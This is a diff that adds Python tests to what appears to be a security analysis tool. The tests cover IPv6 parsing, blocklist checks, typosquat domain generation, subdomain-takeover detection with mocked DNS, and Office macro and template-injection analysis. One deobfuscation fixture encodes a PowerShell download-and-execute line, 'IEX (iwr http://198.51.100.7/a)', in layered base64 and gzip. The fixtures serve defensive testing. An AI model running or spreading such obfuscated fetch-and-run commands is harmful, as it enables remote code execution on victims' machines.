@@ -733,3 +733,59 @@ def test_loudness(tmp_path):
     subprocess.run(["ffmpeg", "-v", "error", "-y", "-f", "lavfi", "-i", "sine=f=440:d=2", str(wav)], check=True)
     out = go("loudness", path=str(wav), silence="-50 dB")
     assert "LUFS" in out and "vs Spotify" in out
+
+
+def test_network_and_domain_0_20(monkeypatch):
+    out = go("ipv6", address="fe80::21a:2bff:fe3c:4d5e")
+    assert "00:1a:2b:3c:4d:5e" in out and "link-local" in out
+    assert "192.0.2.4" in go("ipv6", address="2002:c000:204::1")
+    with pytest.raises(ToolError):
+        go("ipv6", address="10.0.0.1")
+    with pytest.raises(ToolError, match="private"):
+        go("blocklists", target="192.168.1.1")
+    from ego.tools import domain
+
+    typos = domain._typos("example", "com")
+    assert {"exmple.com", "exampel.com", "examp1e.com", "example.net", "example-login.com"} <= typos and "example.com" not in typos
+
+    class Ans(list):
+        pass
+
+    class Target:
+        target = type("T", (), {"to_text": lambda self: "gone.herokuapp.com."})()
+
+    import dns.resolver
+
+    def resolve(self, name, rtype):
+        if rtype == "CNAME":
+            return [Target()]
+        raise dns.resolver.NXDOMAIN
+
+    monkeypatch.setattr(domain, "_ct_names", lambda d: {"shop.example.com": "2024-01-01"})
+    monkeypatch.setattr(dns.resolver.Resolver, "resolve", resolve)
+    out = go("takeover", domain="example.com", extra="")
+    assert "DANGLING" in out and "herokuapp.com" in out and "1 at risk" in out
+
+
+def test_files_and_scripts_0_20(tmp_path):
+    import base64
+    import gzip
+    import zipfile
+
+    doc = tmp_path / "x.docm"
+    with zipfile.ZipFile(doc, "w") as z:
+        z.writestr("docProps/core.xml", "<x><dc:creator>Alice</dc:creator></x>")
+        z.writestr("word/document.xml", "<w:document/>")
+        z.writestr("word/vbaProject.bin", b"..Document_Open..")
+        z.writestr("word/_rels/settings.xml.rels", '<Relationship Type="http://x/attachedTemplate" Target="http://e.example/t" TargetMode="External"/>')
+    out = go("office", path=str(doc))
+    assert "Alice" in out and "macros that run on open" in out and "template injection" in out
+    inner = base64.b64encode("IEX (iwr http://198.51.100.7/a)".encode("utf-16-le")).decode()
+    outer = base64.b64encode(gzip.compress(f"powershell -enc {inner}".encode())).decode()
+    out = go("deobfuscate", data=outer)
+    assert "layer 2" in out and "198[.]51[.]100[.]7" in out and "IEX" in out
+    assert go("deobfuscate", data="hello") == "Nothing encoded found"
+    a = go("test-data", count="5", format="CSV", seed="1")
+    assert a == go("test-data", count="5", format="CSV", seed="1") and a.count("\n") == 5 and "@example.com" in a
+    with pytest.raises(ToolError):
+        go("test-data", count="0", format="JSON", seed="")
